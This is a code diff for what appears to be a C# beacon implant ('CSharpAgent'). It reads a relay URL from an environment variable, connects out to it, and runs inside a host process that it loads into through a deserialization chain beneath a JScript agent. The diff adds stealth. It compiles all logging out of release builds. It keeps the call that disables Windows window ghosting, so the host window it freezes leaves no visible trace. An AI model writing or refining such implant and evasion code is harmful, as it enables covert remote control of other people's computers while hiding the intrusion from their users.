@@ -41,16 +41,22 @@ namespace CSharpAgent
             if (_entered) return;
             _entered = true;
 
+#if DEBUG
             Logger.Info("[1] Starting program execution");
+#endif
 
             var beaconUrl = Environment.GetEnvironmentVariable("H_URL");
             if (string.IsNullOrEmpty(beaconUrl))
             {
-                Logger.Info("[exit] no H_URL — nothing to beacon, returning. Launch from a shell that has it: set H_URL=ws://<relay>/ && csharp-agent-<net2>-<arch>.exe");
+#if DEBUG
+                Logger.Info("[exit] no H_URL - nothing to beacon, returning. Launch from a shell that has it: set H_URL=ws://<relay>/ && csharp-agent-<net2>-<arch>.exe");
+#endif
                 return;
             }
 
+#if DEBUG
             Logger.Info("[2] H_URL {0}", beaconUrl);
+#endif
 
 
             // A URL never legitimately carries control/format chars or edge whitespace —
@@ -65,18 +71,26 @@ namespace CSharpAgent
             }
             if (wireUrl.Length == 0)
             {
-                Logger.Info("[exit] H_URL blank — carried only whitespace/control chars, nothing to beacon");
+#if DEBUG
+                Logger.Info("[exit] H_URL blank - carried only whitespace/control chars, nothing to beacon");
+#endif
                 return;
             }
 
             // This is the host's interface thread when the chain loaded us, and Run never returns
-            // it: the host's windows are about to hang for good. Ghosting goes off first — the
-            // hung window's ghost is an unowned window with a taskbar button (HostWindow).
-            Logger.Info("[host] window ghosting {0}", HostWindow.DisableGhosting() ? "off" : "left on - user32 did not answer");
+            // it: the host's windows are about to hang for good. Ghosting goes off first - the
+            // hung window's ghost is an unowned window with a taskbar button (HostWindow). The
+            // switch is made outside the log's guard: a plain build parks the thread just the same.
+            bool ghostingOff = HostWindow.DisableGhosting();
+#if DEBUG
+            Logger.Info("[host] window ghosting {0}", ghostingOff ? "off" : "left on - user32 did not answer");
+#endif
             Beacon.Run(wireUrl);
-            Logger.Info("[exit] Run returned — a fatal transport/protocol exit (see the last [exit] " +
+#if DEBUG
+            Logger.Info("[exit] Run returned - a fatal transport/protocol exit (see the last [exit] " +
                 "line above this one, if any). Process ends; the JScript agent underneath " +
                 "resumes when this run was a deserialization.");
+#endif
 
         }
     }
